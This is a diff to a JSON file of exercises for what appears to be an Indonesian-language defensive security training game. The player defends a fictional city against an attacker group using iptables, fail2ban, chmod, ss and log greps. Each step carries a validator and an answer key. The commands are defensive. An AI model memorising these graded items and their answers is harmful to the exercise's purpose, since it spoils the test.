+    {"goal": "Blokir alamat server payload {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir sumber payload mencegah pengunduhan ulang skrip jahat.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Perbaiki Izin Kunci Privat",
+   "pre": null,
+   "summary": "Pastikan berkas sensitif hanya dapat dibaca pemiliknya.",
+   "steps": [
+    {"goal": "Cari skrip atau berkas tersembunyi yang baru diubah di /tmp memakai find atau ls -la /tmp.", "ok": {"type": "any", "items": [{"type": "prefix", "value": "find /tmp"}, {"type": "exact", "value": "ls -la /tmp"}, {"type": "exact", "value": "ls -al /tmp"}]}, "out": "-rwxrwxrwx 1 www www 420 /tmp/.dropper.sh", "why": "Direktori /tmp yang writable sering dipakai penyerang menaruh alat sementara.", "hint": "Contoh: ls -la /tmp", "ans": "ls -la /tmp"},
+    {"goal": "Amankan izin berkas kunci /etc/ssl/private/arunika.key menjadi 600 dengan chmod.", "ok": {"type": "exact", "value": "chmod 600 /etc/ssl/private/arunika.key"}, "out": "Izin berkas arunika.key diubah ke -rw------- (600).", "why": "Mode 600 memastikan kunci privat hanya dapat diakses oleh pemiliknya.", "hint": "Format: chmod 600 /etc/ssl/private/arunika.key", "ans": "chmod 600 /etc/ssl/private/arunika.key"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Cek Kesehatan Sistem & Disk",
+   "pre": null,
+   "summary": "Serangan log atau dump dapat memenuhi disk dan melumpuhkan layanan.",
+   "steps": [
+    {"goal": "Periksa kapasitas disk yang tersisa dengan df -h.", "ok": {"type": "any", "items": [{"type": "exact", "value": "df -h"}, {"type": "exact", "value": "df"}]}, "out": "/dev/sda1  40G  31G  9G  78% /", "why": "Disk penuh akibat banjir log bisa menghentikan database dan pencatatan keamanan.", "hint": "Contoh: df -h", "ans": "df -h"},
+    {"goal": "Periksa beban rata-rata sistem memakai uptime atau top -b -n 1.", "ok": {"type": "any", "items": [{"type": "exact", "value": "uptime"}, {"type": "prefix", "value": "top "}]}, "out": "load average: 1.85, 1.40, 1.12", "why": "Memantau load average membantu menilai apakah sistem mulai pulih setelah containment.", "hint": "Contoh: uptime", "ans": "uptime"}
+   ]
+  },
+  {
+   "title": "Restart Layanan Terdampak",
+   "pre": null,
+   "summary": "Setelah proses liar dibersihkan dan IP diblokir, pulihkan layanan warga dengan aman.",
+   "steps": [
+    {"goal": "Blokir alamat penyerang {ip} terlebih dahulu sebelum memulihkan layanan.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Menutup sumber serangan sebelum restart mencegah layanan langsung tumbang lagi.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"},
+    {"goal": "Mulai ulang layanan portal (nginx) menggunakan systemctl.", "ok": {"type": "exact", "value": "systemctl restart nginx"}, "out": "nginx restarted and active.", "why": "Restart membersihkan worker yang macet akibat serangan sebelumnya.", "hint": "Format: systemctl restart nginx", "ans": "systemctl restart nginx"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Tutup Celah Adaptif",
+   "pre": null,
+   "summary": "Saat penyerang mengalihkan strategi, terapkan batas laju dan blokir serentak.",
+   "steps": [
+    {"goal": "Periksa aturan firewall aktif di iptables secara numerik.", "ok": {"type": "regex", "value": "^iptables (-[a-zA-Z]*L[a-zA-Z]*|--list)( -[a-zA-Z]+)*$"}, "out": "Chain INPUT (policy DROP)\nDROP all {ip} anywhere", "why": "Meninjau aturan yang ada memastikan lapisan pertahanan merata di semua port.", "hint": "Contoh: iptables -L -n", "ans": "iptables -L -n"},
+    {"goal": "Tambahkan batas koneksi ke port 22 untuk menahan pengalihan brute force: maksimal 5 koneksi per menit.", "ok": {"type": "regex", "value": "^iptables -A INPUT -p tcp --dport 22 -m limit --limit [0-9]+/(m|min|minute|s|sec) -j ACCEPT$"}, "out": "Rule rate limit SSH ditambahkan.", "why": "Rate limit pada port SSH menahan peralihan serangan ke jalur autentikasi.", "hint": "Format: iptables -A INPUT -p tcp --dport 22 -m limit --limit 5/min -j ACCEPT", "ans": "iptables -A INPUT -p tcp --dport 22 -m limit --limit 5/min -j ACCEPT"}
+   ]
+  },
+  {
+   "title": "Audit Parameter Jaringan Kernel",
+   "pre": null,
+   "summary": "Pengaturan sysctl memperkuat ketahanan OS terhadap spoofing dan flood.",
+   "steps": [
+    {"goal": "Periksa status parameter net.ipv4.tcp_syncookies memakai sysctl.", "ok": {"type": "exact", "value": "sysctl net.ipv4.tcp_syncookies"}, "out": "net.ipv4.tcp_syncookies = 1", "why": "Memastikan proteksi SYN flood pada kernel tetap aktif.", "hint": "Format: sysctl net.ipv4.tcp_syncookies", "ans": "sysctl net.ipv4.tcp_syncookies"},
+    {"goal": "Blokir sumber serangan adaptif {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Setiap perubahan arah serangan tetap ditindak cepat di perimeter.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Tuning Otomasi fail2ban",
+   "pre": null,
+   "summary": "Otomasi tetap harus diawasi agar trafik sah warga tidak ikut terkunci.",
+   "steps": [
+    {"goal": "Periksa status jail nginx-http-auth melalui fail2ban-client.", "ok": {"type": "exact", "value": "fail2ban-client status nginx-http-auth"}, "out": "Status for the jail: nginx-http-auth\n`- Banned IP list: {ip}", "why": "Memeriksa status jail web memastikan aturan otomasi berjalan wajar.", "hint": "Format: fail2ban-client status nginx-http-auth", "ans": "fail2ban-client status nginx-http-auth"},
+    {"goal": "Ban alamat penyerang {ip} di jail sshd.", "ok": {"type": "exact", "value": "fail2ban-client set sshd banip {ip}"}, "out": "{ip} banned", "why": "Koordinasi antar jail menutup pergerakan penyerang di beberapa port.", "hint": "Format: fail2ban-client set sshd banip {ip}", "ans": "fail2ban-client set sshd banip {ip}"}
+   ]
+  },
+  {
+   "title": "Lacak Sumber Terbanyak",
+   "pre": null,
+   "summary": "Gunakan log untuk memastikan target blokir otomatis adalah penyerang sebenarnya.",
+   "steps": [
+    {"goal": "Cari kemunculan {ip} pada /var/log/nginx/access.log.", "ok": {"type": "prefix", "value": "grep {ip} /var/log/nginx/access.log"}, "out": "{ip} GET / 200 12 (940 req/min, User-Agent kosong)", "why": "User-Agent kosong dan request seragam membuktikan trafik berasal dari skrip bot.", "hint": "Format: grep {ip} /var/log/nginx/access.log", "ans": "grep {ip} /var/log/nginx/access.log"},
+    {"goal": "Blokir bot {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir bot terverifikasi menjaga performa web tetap tinggi tanpa salah blokir.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Inspeksi Menjelang Blackout",
+   "pre": null,
+   "summary": "Pastikan aturan firewall, layanan, dan port siap menghadapi puncak serangan.",
+   "steps": [
+    {"goal": "Lihat seluruh port listening dan prosesnya dengan ss -tulnp.", "ok": {"type": "regex", "value": "^ss -(?=[a-z]*t)(?=[a-z]*l)(?=[a-z]*n)(?=[a-z]*p)[a-z]+$"}, "out": "LISTEN 0.0.0.0:80 (nginx)\nLISTEN 0.0.0.0:443 (nginx)\nLISTEN 127.0.0.1:3306 (mysqld)", "why": "Database kini hanya mendengarkan di localhost (127.0.0.1), tidak terbuka ke publik.", "hint": "Contoh: ss -tulnp", "ans": "ss -tulnp"},
+    {"goal": "Periksa status firewall UFW bernomor.", "ok": {"type": "exact", "value": "ufw status numbered"}, "out": "Status: active\n[1] 80/tcp ALLOW Anywhere\n[2] 443/tcp ALLOW Anywhere", "why": "Daftar aturan bersih dan minimalis sebelum hari puncak.", "hint": "Format: ufw status numbered", "ans": "ufw status numbered"}
+   ]
+  },
+  {
+   "title": "Simpan Konfigurasi Firewall",
+   "pre": null,
+   "summary": "Aturan firewall harus persisten agar tidak hilang jika perangkat melakukan restart.",
+   "steps": [
+    {"goal": "Simpan aturan iptables saat ini menggunakan iptables-save.", "ok": {"type": "any", "items": [{"type": "exact", "value": "iptables-save"}, {"type": "prefix", "value": "iptables-save "}]}, "out": "# Generated by iptables-save\n*filter\n:INPUT DROP [0:0]\nCOMMIT", "why": "iptables-save mengekspor aturan aktif agar tetap bertahan lintas reboot.", "hint": "Contoh: iptables-save", "ans": "iptables-save"},
+    {"goal": "Blokir IP pengintai awal Blackout {ip}.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Menindak pengintai awal memperlemah koordinasi gelombang pembuka.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   }
  ],
@@ -432,56 +545,57 @@
    "pre": null,
    "summary": "Audit aturan berkala dan respons cepat adalah bagian dari pertahanan berlapis.",
    "steps": [
-    {
-     "goal": "Tinjau aturan firewall yang aktif sebelum serangan puncak.",
-     "ok": {
-      "type": "regex",
-      "value": "^iptables (-[a-zA-Z]*L[a-zA-Z]*|--list)( -[a-zA-Z]+)*$"
-     },
-     "out": "Chain INPUT (policy ACCEPT)\ntarget  prot source        destination\nDROP    all  10.66.12.4    anywhere\nACCEPT  tcp  anywhere      anywhere  dpt:80 limit: avg 25/sec\n\nChain FORWARD (policy ACCEPT)",
-     "why": "Audit aturan memastikan tidak ada celah atau aturan usang. Perhatikan policy ACCEPT: di sistem produksi lebih aman memakai default-deny.",
-     "hint": "Contoh: iptables -L -n",
-     "ans": "iptables -L -n"
-    },
-    {
-     "goal": "Blokir IP komando MANTIS {ip} sebelum Blackout dimulai.",
-     "ok": {
-      "type": "block_ip"
-     },
-     "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.",
-     "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.",
-     "hint": "Format: iptables -A INPUT -s {ip} -j DROP",
-     "ans": "iptables -A INPUT -s {ip} -j DROP"
-    }
+    {"goal": "Tinjau aturan firewall yang aktif sebelum serangan puncak.", "ok": {"type": "regex", "value": "^iptables (-[a-zA-Z]*L[a-zA-Z]*|--list)( -[a-zA-Z]+)*$"}, "out": "Chain INPUT (policy DROP)\ntarget  prot source        destination\nDROP    all  10.66.12.4    anywhere\nACCEPT  tcp  anywhere      anywhere  dpt:80 limit: avg 25/sec", "why": "Audit aturan memastikan tidak ada celah atau aturan usang sebelum gelombang utama datang.", "hint": "Contoh: iptables -L -n", "ans": "iptables -L -n"},
+    {"goal": "Blokir IP komando MANTIS {ip} sebelum Blackout memuncak.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   },
   {
-   "title": "Bersihkan Aturan Usang",
+   "title": "Bersihkan Aturan Usang Final",
    "pre": null,
    "summary": "Aturan sementara yang terlupa menjadi celah. Audit dan bersihkan secara berkala.",
    "steps": [
-    {
-     "goal": "Tampilkan aturan UFW dengan nomor urut.",
-     "ok": {
-      "type": "exact",
-      "value": "ufw status numbered"
-     },
-     "out": "     To          Action  From\n[1] 22/tcp      ALLOW   192.168.1.0/24\n[2] 80/tcp      ALLOW   Anywhere\n[3] 8080/tcp    ALLOW   Anywhere   (izin sementara)",
-     "why": "Daftar bernomor memudahkan menghapus aturan tertentu tanpa salah sasaran.",
-     "hint": "Contoh: ufw status numbered",
-     "ans": "ufw status numbered"
-    },
-    {
-     "goal": "Aturan nomor 3 adalah izin sementara yang sudah tidak dipakai. Hapus aturan itu.",
-     "ok": {
-      "type": "exact",
-      "value": "ufw delete 3"
-     },
-     "out": "Rule deleted",
-     "why": "Menghapus izin yang tidak lagi diperlukan menutup celah yang sering terlupakan.",
-     "hint": "Format: ufw delete 3",
-     "ans": "ufw delete 3"
-    }
+    {"goal": "Tampilkan aturan UFW dengan nomor urut.", "ok": {"type": "exact", "value": "ufw status numbered"}, "out": "     To          Action  From\n[1] 22/tcp      ALLOW   10.8.0.0/24\n[2] 80/tcp      ALLOW   Anywhere\n[3] 8080/tcp    ALLOW   Anywhere   (izin sementara)", "why": "Daftar bernomor memudahkan menghapus aturan tertentu tanpa salah sasaran.", "hint": "Contoh: ufw status numbered", "ans": "ufw status numbered"},
+    {"goal": "Aturan nomor 3 adalah izin sementara yang sudah tidak dipakai. Hapus aturan itu.", "ok": {"type": "exact", "value": "ufw delete 3"}, "out": "Rule deleted", "why": "Menghapus izin yang tidak lagi diperlukan menutup celah yang sering terlupakan.", "hint": "Format: ufw delete 3", "ans": "ufw delete 3"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Pertahanan Puncak Berantai",
+   "pre": null,
+   "summary": "Padukan korelasi log dan blokir perimeter saat semua jenis serangan turun bersama.",
+   "steps": [
+    {"goal": "Cari semua jejak serangan {ip} di /var/log/ secara rekursif.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep -r"}, {"type": "contains", "value": "{ip}"}, {"type": "contains", "value": "/var/log"}]}, "out": "syslog: SCAN {ip}\nauth.log: Failed password {ip}\naccess.log: FLOOD {ip}", "why": "Korelasi cepat memastikan kita memblokir koordinator serangan utama.", "hint": "Format: grep -r {ip} /var/log", "ans": "grep -r {ip} /var/log"},
+    {"goal": "Blokir koordinator serangan {ip} dengan iptables atau ufw.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir sumber utama memotong serangan di semua node.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Jaga Layanan Portal Tetap Hidup",
+   "pre": null,
+   "summary": "Kombinasikan rate limit dan verifikasi layanan di tengah serangan total.",
+   "steps": [
+    {"goal": "Periksa status layanan portal (nginx) menggunakan systemctl.", "ok": {"type": "exact", "value": "systemctl status nginx"}, "out": "● nginx.service - Active: active (running)", "why": "Memastikan layanan publik tetap hidup selama serangan puncak.", "hint": "Format: systemctl status nginx", "ans": "systemctl status nginx"},
+    {"goal": "Blokir alamat botnet utama {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Mengurangi beban botnet menjaga SLA uptime di atas 70%.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Pertahanan Akhir Arunika",
+   "pre": null,
+   "summary": "Hari ke-30: gabungkan deteksi, isolasi, dan verifikasi terakhir untuk menutup Operation Blackout.",
+   "steps": [
+    {"goal": "Periksa koneksi jaringan aktif saat ini dengan ss -tuln atau netstat -tuln.", "ok": {"type": "regex", "value": "^(ss|netstat) -(?=[a-z]*l)(?=[a-z]*n)[a-z]+$"}, "out": "tcp LISTEN 0.0.0.0:80\ntcp LISTEN 0.0.0.0:443\ntcp LISTEN 127.0.0.1:3306", "why": "Memverifikasi tidak ada port liar yang terbuka di malam penutupan Festival.", "hint": "Contoh: ss -tuln", "ans": "ss -tuln"},
+    {"goal": "Blokir IP pusat komando terakhir MANTIS {ip}.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP. Serangan akhir MANTIS terhenti!", "why": "Menutup pusat komando terakhir menuntaskan pertahanan 30 hari Arunika Grid.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Verifikasi Penutup 30 Hari",
+   "pre": null,
+   "summary": "Pastikan seluruh layanan publik aktif dan bersih dari koneksi berbahaya.",
+   "steps": [
+    {"goal": "Cek respons web server lokal dengan curl -I http://localhost.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "curl "}, {"type": "contains", "value": "localhost"}]}, "out": "HTTP/1.1 200 OK\nArunika Grid Online!", "why": "Memastikan layanan warga tetap merespons 200 OK hingga detik terakhir.", "hint": "Format: curl -I http://localhost", "ans": "curl -I http://localhost"},
+    {"goal": "Blokir sisa serangan dari {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Disiplin prosedur hingga akhir menjaga kota tetap aman.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   }
  ]
